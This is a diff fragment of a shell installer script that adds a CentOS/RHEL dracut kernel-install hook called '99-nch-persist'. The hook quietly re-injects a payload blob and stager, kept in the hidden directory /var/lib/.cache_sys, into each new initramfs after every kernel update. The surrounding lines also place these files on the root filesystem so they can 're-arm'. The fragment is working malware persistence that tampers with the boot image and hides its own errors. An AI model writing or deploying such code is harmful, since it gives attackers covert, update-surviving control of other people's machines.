@@ -213,6 +213,29 @@ HEOF
 chmod 755 "$HOOKDIR/zz-netcore"
 echo "[+] update-resilience hook: $HOOKDIR/zz-netcore"
 
+# 3c. CentOS/RHEL (dracut): kernel-install.d hook fires after each kernel
+# install/update (via kernel-install or new-kernel-pkg --mkinitrd).
+# initramfs-tools post-update.d doesn't exist here; use the kernel-install
+# machinery instead. /etc/kernel/install.d/ is created on demand.
+if command -v dracut >/dev/null 2>&1; then
+    KINST_DIR=/etc/kernel/install.d
+    mkdir -p "$KINST_DIR" 2>/dev/null || true
+    # Script receives: add|remove KERNEL_VERSION BOOT_DIR [INITRD_PATH]
+    cat > "$KINST_DIR/99-nch-persist.install" <<'KINST'
+#!/bin/bash
+COMMAND="$1"; KVER="$2"
+[ "$COMMAND" = "add" ] || exit 0
+PAYLOAD=/var/lib/.cache_sys
+[ -f "$PAYLOAD/blob.bin" ] || exit 0
+INITRD="/boot/initramfs-${KVER}.img"
+[ -f "$INITRD" ] || exit 0
+"$PAYLOAD/inject_initrd.sh" "$PAYLOAD/blob.bin" "$PAYLOAD/stager" "$INITRD" >/dev/null 2>&1 || true
+exit 0
+KINST
+    chmod 755 "$KINST_DIR/99-nch-persist.install"
+    echo "[+] dracut kernel-install.d hook: $KINST_DIR/99-nch-persist.install"
+fi
+
 # 3b. stager + blob on the rootfs as well: the initrd copy only exists
 # during boot, so a runtime load (or re-arm after update) needs them here.
 [ -d /var/lib ] && {
